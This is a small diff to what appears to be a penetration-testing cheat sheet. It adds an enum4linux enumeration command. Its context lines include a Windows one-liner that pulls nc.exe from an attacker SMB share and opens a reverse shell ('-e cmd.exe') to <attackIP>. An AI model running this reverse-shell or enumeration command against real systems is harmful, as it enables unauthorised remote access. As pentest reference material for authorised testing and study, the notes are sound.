@@ -20,5 +20,8 @@ python /some/path/impacket/examples/smbserver.py share .
 copy \\<attackIP>\share\nc.exe C:\nc.exe;C:\nc.exe <attackIP> <PORT> -e cmd.exe
 ```
 
-### Alternative
+### enum4linux
 https://github.com/CiscoCXSecurity/enum4linux
+```
+enum4linux -a -M -l -d <IP> 2>&1 | tee "/home/user/scans/enum4linux.txt"
+```
